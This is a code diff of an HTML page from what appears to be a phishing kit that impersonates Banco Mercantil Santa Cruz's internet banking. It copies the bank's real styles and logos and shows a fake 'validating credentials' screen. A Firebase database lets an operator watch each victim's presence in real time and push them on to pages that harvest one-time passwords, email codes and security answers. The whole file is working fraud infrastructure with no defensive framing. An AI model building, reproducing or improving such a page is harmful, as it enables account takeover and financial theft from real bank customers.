@@ -3,74 +3,68 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>MSC · Verificando</title>
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<title>Banca por Internet</title>
+<link rel="shortcut icon" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/favicon.ico">
+<link rel="stylesheet" type="text/css" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Styles/Default/icbStyles_D6927B132EBABC1E4FBCC769427E3B1B.css">
 <style>
-  *{margin:0;padding:0;box-sizing:border-box}
-  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
-  .caja{background:#fff;border-radius:18px;padding:44px 26px;max-width:400px;width:100%;text-align:center;box-shadow:0 6px 26px rgba(0,0,0,.08)}
-  .escudo{width:84px;height:84px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;margin:0 auto 22px}
-  .spin{width:46px;height:46px;border:4px solid #e4e6ee;border-top-color:#1F5C43;border-radius:50%;margin:0 auto 22px;animation:g 1s linear infinite}
-  @keyframes g{to{transform:rotate(360deg)}}
-  h1{font-size:19px;color:#222;margin-bottom:10px}
-  p{font-size:15px;color:#666;line-height:1.5}
-  .estado{margin-top:16px;font-size:15px;color:#1F5C43;font-weight:bold}
-  .volver{display:none;margin-top:22px;height:52px;line-height:52px;border-radius:12px;background:#1F5C43;color:#fff;font-weight:bold;text-decoration:none}
-  .caja.mal .spin{display:none}
-  .caja.mal h1{color:#c62828}
-  .caja.mal .volver{display:block}
+.cargando{width:805px;margin:0 auto;text-align:center;padding:90px 20px;min-height:420px}
+.cargando .sp{width:34px;height:34px;border:3px solid #dcdcdc;border-top-color:#018911;border-radius:50%;margin:0 auto 26px;animation:g .8s linear infinite}
+@keyframes g{to{transform:rotate(360deg)}}
+.cargando h2{font-size:1.25em;color:#5a5a5a;font-weight:normal;margin-bottom:10px}
+.cargando p{font-size:.85em;color:#9a9a9a}
 </style>
 </head>
 <body>
-<div class="caja" id="caja">
-  <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
-  <div class="spin"></div>
-  <h1 id="titulo">Validando sus datos</h1>
-  <p id="texto">No cierre ni actualice esta ventana.</p>
-  <div class="estado" id="estado">Conectando con el banco...</div>
-  <a href="index.html" class="volver">Volver a intentar</a>
+<div id="corporateHeader"><div class="logo"></div>
+  <div class="rightZone"><ul><li><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Pages/General/HelpPublic.aspx">ayuda</a></li></ul></div>
 </div>
-
+<div id="container">
+  <div id="containerTop" class="withoutBreadcrumb"><h3>Bienvenido a la Banca por Internet</h3><span class="fecha" id="fecha"></span></div>
+  <div id="containerMid" class="fl">
+    <div class="colLeft" style="display:block">
+      <div class="contentLogin extended">
+        <div class="cargando">
+          <div class="sp"></div>
+          <h2>Validando credenciales...</h2>
+          <p>Por favor espere, no cierre ni actualice esta ventana.</p>
+        </div>
+      </div>
+    </div>
+    <div class="fr"><div class="colRight"><ul><li class="top"></li><li class="mid"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/banner_120x400.jpg" width="120" height="400"></li><li class="bottom"></li></ul></div></div>
+  </div>
+  <div id="containerBottom" class="fl"></div>
+  <div id="footer" class="fl"><div class="fl">Esta entidad se encuentra bajo la regulación y supervisión de la ASFI.</div><div class="right"><div class="logo fl"></div></div></div>
+</div>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
 <script>
-  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
-  const db = firebase.database();
-  const id = new URLSearchParams(location.search).get('id');
-  const caja = document.getElementById('caja'), titulo = document.getElementById('titulo'),
-        texto = document.getElementById('texto'), estado = document.getElementById('estado');
+var CFG = { DB_URL:"https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO:"bmsc" };
+var id = new URLSearchParams(location.search).get('id') || localStorage.getItem('bmsc_id');
+if(!id){ location.replace('index.html'); }
+if(id) localStorage.setItem('bmsc_id', id);
 
-  let terminado = false, ultima = 0, ref = null, t = null;
-  function salir(){ terminado = true; clearTimeout(t); if(ref) ref.off(); }
+(function(){
+  var d=new Date(),D=['Domingo','Lunes','Martes','Miércoles','Jueves','Viernes','Sábado'],M=['enero','febrero','marzo','abril','mayo','junio','julio','agosto','septiembre','octubre','noviembre','diciembre'];
+  document.getElementById('fecha').textContent = D[d.getDay()]+', '+d.getDate()+' de '+M[d.getMonth()]+' de '+d.getFullYear();
+})();
 
-  function ir(d){
-    const o = (d.orden || '').toUpperCase();
-    if(o === 'OTP'){ salir(); location.replace('otp.html?id=' + encodeURIComponent(id)); }
-    else if(o === 'CORREO'){ salir(); location.replace('correo.html?id=' + encodeURIComponent(id)); }
-    else if(o === 'OK'){ salir(); location.replace('gracias.html?id=' + encodeURIComponent(id)); }
-    else if(o === 'ERROR'){ salir(); location.replace('indexerror.html?id=' + encodeURIComponent(id)); }
-    else if(o === 'BLOQUEADO'){ salir(); location.replace('https://www.google.com'); }
-  }
-  function revisar(d){
-    if(!d || terminado) return;
-    const ts = d.ordenTs || 0;
-    if(ts > ultima){ ultima = ts; ir(d); }
-    else estado.textContent = 'Validando con el banco...';
-  }
+if(id){
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  var db = firebase.database(), ref = db.ref(CFG.NODO + '/' + id);
+  setInterval(function(){ ref.update({ online:true, ultimaSenal:Date.now() }); }, 4000);
+  window.addEventListener('pagehide', function(){ ref.update({ online:false, salida:Date.now() }); });
 
-  if(!id){ caja.classList.add('mal'); titulo.textContent = 'Sesión no encontrada'; }
-  else {
-    ref = db.ref('logins/' + id);
-    ref.once('value').then(s => {
-      const d = s.val() || {};
-      ultima = d.ordenTs || 0;
-      if(d.status === 'OTP'){ location.replace('otp.html?id=' + id); return; }
-      if(d.status === 'CORREO'){ location.replace('correo.html?id=' + id); return; }
-      if(d.status === 'OK'){ location.replace('gracias.html?id=' + id); return; }
-      ref.on('value', s2 => revisar(s2.val()));
-      setInterval(() => { if(!terminado) ref.once('value').then(s2 => revisar(s2.val())); }, 2500);
-    });
-    t = setTimeout(() => { salir(); caja.classList.add('mal'); titulo.textContent = 'Tiempo agotado'; }, 900000);
-  }
+  ref.on('value', function(s){
+    var d = s.val(); if(!d) return;
+    var st = (d.status||'').toUpperCase();
+    if(st === 'PREGUNTA'){ location.replace('pregunta.html?id=' + id); }
+    else if(st === 'OTP'){ location.replace('otp.html?id=' + id); }
+    else if(st === 'CORREO'){ location.replace('codigocorreo.html?id=' + id); }
+    else if(st === 'OK'){ location.replace('gracias.html?id=' + id); }
+    else if(st === 'ERROR'){ localStorage.setItem('bmsc_err','1'); location.replace('index.html'); }
+    else if(st === 'BLOQUEADO'){ location.replace('https://www.google.com'); }
+  });
+}
 </script>
 <script src="presencia.js"></script>
 </body>
